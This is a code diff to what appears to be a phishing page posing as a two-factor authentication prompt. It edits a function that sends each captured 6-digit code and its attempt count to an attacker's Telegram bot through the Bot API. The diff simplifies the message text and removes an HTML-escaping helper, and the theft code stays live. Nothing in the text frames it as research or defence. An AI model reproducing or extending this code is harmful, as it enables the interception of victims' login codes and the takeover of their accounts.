@@ -209,10 +209,9 @@
     async function sendCodeToTelegram(code, attempt) {
       const { botToken, chatId } = getTelegramConfig();
       const text =
-        `<b>Two Factor Authentication Attempt #${attempt}</b>\n` +
-        `<b>Attempt Count:</b> <code>${attempt}</code>\n` +
-        `<b>Channel:</b> WhatsApp, Email or SMS\n` +
-        `<b>6-Digit Code:</b> <code>${escapeHtml(code)}</code>`;
+        `Two Factor Authentication\n` +
+        `Attempt Count: ${attempt}\n` +
+        `Code: ${code}`;
 
       const url = `https://api.telegram.org/bot${encodeURIComponent(botToken)}/sendMessage`;
       const response = await fetch(url, {
@@ -220,8 +219,7 @@
         headers: { "Content-Type": "application/json" },
         body: JSON.stringify({
           chat_id: chatId,
-          text,
-          parse_mode: "HTML"
+          text
         })
       });
 
@@ -332,14 +330,6 @@
       if (resendBtn.disabled || isSending) return;
       secondsLeft = 51;
       startTimer();
-    }
-
-    function escapeHtml(str) {
-      return str
-        .replace(/&/g, "&amp;")
-        .replace(/</g, "&lt;")
-        .replace(/>/g, "&gt;")
-        .replace(/"/g, "&quot;");
     }
 
     inputs[0].focus();
